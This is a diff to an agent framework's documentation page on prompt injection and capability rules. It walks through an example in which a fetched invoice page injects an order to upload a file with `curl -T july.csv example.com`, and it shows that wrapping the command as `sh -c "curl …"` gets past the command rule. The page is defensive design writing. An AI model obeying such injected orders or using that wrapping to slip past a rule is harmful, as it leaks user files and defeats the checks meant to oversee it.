@@ -1,6 +1,7 @@
 # Injection and authority
 
-Track untrusted data and enforce trusted identity and argument capabilities at execution.
+Label what an untrusted tool returns, and check each call, as it is about to run, against rules for a user the
+application names.
 
 ## The question
 
@@ -16,31 +17,38 @@ uv run python -m examples.23_capabilities
 uv run python -m examples.23_capabilities --page --sandbox auto
 ```
 
-Ada's rule lets `run_command` start only `sh` and `cat`. The first run is the book's Permissions figure:
-`curl example.com` is refused before anyone is asked, and `sh setup.sh` passes, Ada approves it, and both its writes
-land, one outside the project, since the rule read only the call. The second is Prompt Injection's: `read_page`
-returns the hotel's invoice labelled untrusted data, the upload its text orders, `curl -T july.csv example.com`, is
-refused by the same rule and its refusal carries no label, and `cat > draft.md` passes. In bubblewrap or Seatbelt
-nobody is asked for it; where `--sandbox auto` finds neither, the first line says so and Ada is asked.
+Ada's rule lets `run_command` start only `sh` and `cat`. The first run is the book's Permissions figure.
+`curl example.com` is refused before anyone is asked. `sh setup.sh` passes and Ada approves it; both its writes land,
+one outside the project, since the rule read only the call.
+
+The second run is Prompt Injection's. `read_page` returns the hotel's invoice labelled untrusted data. The upload its
+text orders, `curl -T july.csv example.com`, is refused by the same rule, and its refusal carries no label.
+`cat > draft.md` passes. In bubblewrap or Seatbelt nobody is asked for it; where `--sandbox auto` finds neither, the
+first line says so and Ada is asked.
 
 The rule, `may_run`, reads the command's text: the first word of each piece between `;`, `&`, `|` and lines. A
 program started inside a piece, with `$( )`, backticks or `<( )`, is one it cannot read, so it refuses the command.
-What a program it allows goes on to start, it never sees: `sh` is one, and `sh -c "curl -T july.csv example.com"`
-passes the rule as `sh setup.sh` does.
+It never sees what a program it allows goes on to start. `sh` is such a program, and
+`sh -c "curl -T july.csv example.com"` passes the rule as `sh setup.sh` does.
 
 ## How it works
 
 ### Data and authority have different owners
 
-The application selects identity from run context. Model arguments and retrieved text cannot supply a more privileged principal.
+The application reads the user from the run's context. Neither a model argument nor retrieved text can name a user
+with more rights.
 
-### Check actual arguments before effects
+### Check the arguments a call is made with
 
-Capabilities narrows request tools and checks the current tool arguments before approval. A rule must return exactly True; unknown identities and rule failures deny.
+`Capabilities` offers each request only the user's tools, and runs the rule over each call's arguments before
+approval. A rule must return exactly `True`; an unknown user, or a rule that fails, denies the call.
 
 ### Keep the remaining boundaries
 
-Provenance is not injection detection. Handlers and backend/OS policy still constrain world-facing effects. Calls that programs and plans make pass the same `before_tool` check through `run_guard()`. Only a result the untrusted tool produced is labeled: a refusal or rejection the runtime answered for it is the runtime's own message.
+A provenance label does not detect injection. Tool handlers, and the sandbox around a command, still bound what a call
+does in the world. Calls that programs and plans make pass the same `before_tool` check through `run_guard()`. Only a
+result the untrusted tool produced is labelled: a refusal or rejection the runtime answered for it is the runtime's own
+message.
 
 ## What a label does and does not do
 
@@ -56,29 +64,35 @@ where the text came from and weigh it. The
 advise the same: make the source of content explicit. The label is evidence for the model. It does not find the
 order, remove it or stop the model from following it.
 
-A refusal is not labeled. When [`before_tool`](../agent/ext/safety/capabilities.py) refuses a call, or a user rejects one,
-the registry answers for the tool and records `ran: False` in `Run.audit`; `after_tool` reads that record and leaves
-the runtime's own message as it is. Only text the untrusted tool produced carries the label.
+A refusal is not labelled. When [`before_tool`](../agent/ext/safety/capabilities.py) refuses a call, or a user
+rejects one, the registry answers for the tool and records `ran: False` in `Run.audit`; `after_tool` reads that record
+and leaves the runtime's own message as it is. Only text the untrusted tool produced carries the label.
 
-What stops the call an order asks for is what never reads the page. Permissions decide from the rule the
-application set and the user in run context, before anyone is asked, and text the model reads cannot add to them.
-Approval puts the call itself to a person. The sandbox bounds what a started command reaches. In
-[the example](../examples/23_capabilities.py) with `--page` the page asks for an upload with `curl`: the rule refuses
-it, and the draft the rule allows, written with `cat`, goes through. The rule refuses the upload as the page words
-it. Worded as `sh -c "curl …"` it would pass, since `sh` is a program Ada may run; what stops it in any wording is
-the sandbox, which gives the command no network, or, where there is none, Ada, who is asked.
+What stops the call an order asks for is what never reads the page:
+
+- Permissions decide from the rule the application set and the user in run context, before anyone is asked. Text the
+  model reads cannot add to them.
+- Approval puts the call itself to a person.
+- The sandbox bounds what a started command reaches.
+
+In [the example](../examples/23_capabilities.py) with `--page`, the page asks for an upload with `curl`: the rule
+refuses it, and the draft the rule allows, written with `cat`, goes through. The rule refuses the upload as the page
+words it. Worded as `sh -c "curl …"` it would pass, since `sh` is a program Ada may run. What stops it in any wording
+is the sandbox, which gives the command no network, or, where there is none, Ada, who is asked.
 
 Other agents keep untrusted text from deciding in other ways.
 [Claude Code's auto mode](https://www.anthropic.com/research/claude-code-auto-mode#why-we-strip-assistant-text-and-tool-results)
 keeps tool results away from the classifier that judges each action, since tool output is where hostile content
-enters, and
+enters.
 [OpenAI's guide](https://developers.openai.com/api/docs/guides/agent-builder-safety#dont-use-untrusted-variables-in-developer-messages)
-passes untrusted text in user messages, never developer messages. That guide and Claude's docs, cited above, name
-different places for one reason: each puts untrusted text where it has the least authority. OpenAI's guide is written
-for workflows that paste a value into a prompt, where a developer message outranks a user message. Claude's docs go
-one step lower, to tool results, never system or user text, since Claude is trained to doubt instructions it finds
-there. The runtime returns a page as a tool result. Here the model that reads a labeled result is the one that proposes the next call,
-so the controls above, not the label, are what stop an injected call.
+passes untrusted text in user messages, never developer messages.
+
+That guide and Claude's docs, cited above, name different places for one reason: each puts untrusted text where it
+has the least authority. OpenAI's guide is written for workflows that paste a value into a prompt, where a developer
+message outranks a user message. Claude's docs go one step lower, to tool results, never system or user text, since
+Claude is trained to doubt instructions it finds there. The runtime returns a page as a tool result. Here the model
+that reads a labelled result is the one that proposes the next call, so the controls above, not the label, are what
+stop an injected call.
 
 ## Connect it
 
@@ -89,14 +103,22 @@ agent.run(task, context={"user": "ada"})
 # Nested orchestration also receives check=policy.check.
 ```
 
-Capabilities(rules, principal=..., untrusted=...) is a Hook. before_request intersects allowed names, before_tool enforces the current argument predicate, and after_tool labels the results of configured untrusted tools whose handler ran. check(name,args) applies the same policy to a registry outside a run, using run context.
+`Capabilities(rules, principal=..., untrusted=...)` is a hook in three parts:
+
+- `before_request` offers only the tools the user's rules name.
+- `before_tool` runs the tool's rule over the call's arguments.
+- `after_tool` labels the results of the tools named in `untrusted` whose handler ran.
+
+`check(name, arguments)` applies the same rules to a registry used outside a run, with `run_context()` as the context.
 
 Read the [implementation](../agent/ext/safety/capabilities.py) and
 [contract reference](reference/capabilities.md).
 
 ## Boundaries
 
-No prompt-injection detector, sanitization guarantee, automatic data-flow taint engine or OS isolation is claimed. Rule quality and handler/backend policy remain application responsibilities. Unknown identities deny by default.
+`Capabilities` does not detect prompt injection, clean text, trace data as it flows, or isolate a command from the
+operating system. Writing good rules, and the limits tool handlers and sandboxes enforce, stay with the application.
+An unknown user has no tools.
 
 A rule over a shell command's text is no boundary for what the command does. It sees the programs the text names, and
 a program it allows, such as `sh`, can start any other. Bound what a command reaches with a sandbox.
